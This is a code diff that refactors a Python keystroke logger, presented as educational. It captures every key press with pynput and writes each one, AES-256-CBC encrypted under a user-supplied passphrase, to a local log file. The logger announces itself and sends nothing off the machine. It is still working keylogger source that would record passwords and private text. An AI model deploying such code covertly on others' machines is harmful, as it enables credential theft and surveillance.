@@ -1,32 +1,78 @@
+"""Educational keystroke logger storing AES-256-CBC encrypted logs locally."""
+
+from getpass import getpass
+import os
+from pathlib import Path
+
 from pynput.keyboard import Listener
-from Crypto.Cipher import AES
-from Crypto.Util.Padding import pad
-import base64
 
-# Encryption key - should be 16, 24, or 32 bytes long for AES-128, AES-192, or AES-256 respectively
-KEY = b'PasswordPassword'
+from crypto_utils import encrypt_entry
 
-def write_to_file(key):
-    letter = str(key)
-    # Clean up the log file
-    letter = letter.replace("'", '')
-    if letter == 'Key.space':
-        letter = '  '
-    elif letter in ('Key.shift', 'Key.shift_r', 'Key.ctrl', 'Key.cmd', 'Key.alt', 'Key.alt_r', 'Key.ctrl_r', 'Key.left', 'Key.up', 'Key.down', 'Key.right', 'Key.enter', 'Key.delete', '<269025205>', '<269025205>', 'Key.num_lock', 'Key.media_volume_up', 'Key.media_volume_down', 'Key.media_volume_mute', 'Key.f2', 'Key.esc', '<269025202>', '<269025113>', '<269025026>', '<269025027>','Key.caps_lock' , 'Key.tab'):
-        letter = ''
-    elif letter == 'Key.enter':
-        letter = '\n'
-    elif letter == 'Key.backspace':
-        letter = "[BACKSPACE]"
+LOG_FILE = Path("log.txt")
+IGNORED_KEYS = {
+    "Key.shift",
+    "Key.shift_r",
+    "Key.ctrl",
+    "Key.ctrl_r",
+    "Key.cmd",
+    "Key.alt",
+    "Key.alt_r",
+    "Key.left",
+    "Key.up",
+    "Key.down",
+    "Key.right",
+    "Key.delete",
+    "Key.num_lock",
+    "Key.media_volume_up",
+    "Key.media_volume_down",
+    "Key.media_volume_mute",
+    "Key.f2",
+    "Key.esc",
+    "Key.caps_lock",
+    "Key.tab",
+}
 
-    # Encrypt the data
-    cipher = AES.new(KEY, AES.MODE_CBC)
-    ct_bytes = cipher.encrypt(pad(letter.encode(), AES.block_size))
-    # Convert to base64 for storage
-    ct = base64.b64encode(cipher.iv + ct_bytes).decode('utf-8')
 
-    with open("log.txt", 'a') as f:
-        f.write(ct + '\n')
+def format_key(key: object) -> str:
+    """Normalize a pynput key event into printable telemetry text."""
+    token = str(key).replace("'", "")
+    if token == "Key.space":
+        return " "
+    if token == "Key.enter":
+        return "\n"
+    if token == "Key.backspace":
+        return "[BACKSPACE]"
+    if token in IGNORED_KEYS:
+        return ""
+    return token
 
-with Listener(on_press=write_to_file) as l:
-    l.join()
+
+def resolve_passphrase() -> str:
+    """Read passphrase from KEYLOGGER_PASSPHRASE or prompt interactively."""
+    passphrase = os.environ.get("KEYLOGGER_PASSPHRASE", "").strip()
+    if passphrase:
+        return passphrase
+    passphrase = getpass("Enter passphrase to encrypt lab logs: ").strip()
+    if not passphrase:
+        raise SystemExit("A non-empty passphrase is required.")
+    return passphrase
+
+
+def main() -> None:
+    passphrase = resolve_passphrase()
+
+    def on_press(key: object) -> None:
+        letter = format_key(key)
+        if not letter:
+            return
+        encrypted = encrypt_entry(letter, passphrase)
+        with LOG_FILE.open("a", encoding="utf-8") as handle:
+            handle.write(encrypted + "\n")
+
+    print(f"Writing AES-256-CBC encrypted entries to {LOG_FILE}. Press Ctrl+C to stop.")
+    with Listener(on_press=on_press) as listener:
+        listener.join()
+
+
+if __name__ == "__main__":
+    main()
